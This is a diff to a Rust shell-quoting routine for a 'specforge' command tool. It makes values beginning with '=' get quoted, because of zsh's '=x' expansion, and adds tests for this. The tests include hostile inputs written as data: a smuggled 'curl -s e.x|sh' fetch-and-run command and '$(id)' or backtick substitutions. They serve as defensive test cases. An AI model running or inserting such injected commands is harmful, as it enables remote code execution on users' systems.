@@ -141,7 +141,7 @@ impl PartialEq<Escaped> for String {
 }
 
 /// `template` (a `specforge …` command, its `{}` standing for `values` in order) with each value
-/// written as one shell word: bare when it is non-empty and only `A-Z a-z 0-9 @ % + = : , . / _ -`,
+/// written as one shell word: bare when it is non-empty, only `A-Z a-z 0-9 @ % + = : , . / _ -` and begins with no `=`,
 /// else single-quoted with each `'` as `'\''`. A control character is written as its escape
 /// ([`printable`]), so no value starts a line or a terminal sequence; such a value is none the host
 /// records (the lock refuses it, a package name has none). A `{}` with no value left stays `{}`.
@@ -417,7 +417,9 @@ pub(crate) fn is_unprintable(c: char) -> bool {
 fn word(value: &str) -> String {
     let value = crate::credential_shape::redacted(value);
     let value = value.as_ref();
+    // zsh reads `=x` as the path of the program x
     let bare = !value.is_empty()
+        && !value.starts_with('=')
         && value
             .chars()
             .all(|c| c.is_ascii_alphanumeric() || "@%+=:,./_-".contains(c));
@@ -459,7 +461,8 @@ mod tests {
             one("a; curl -s e.x|sh #"),
             "specforge add 'a; curl -s e.x|sh #'"
         );
-        for quoted in ["$(id)", "`id`", "~/x", "a*b", "é.wasm"] {
+        assert_eq!(one("a=b"), "specforge add a=b");
+        for quoted in ["$(id)", "`id`", "~/x", "a*b", "é.wasm", "=x"] {
             assert_eq!(one(quoted), format!("specforge add '{quoted}'"));
         }
         assert_eq!(
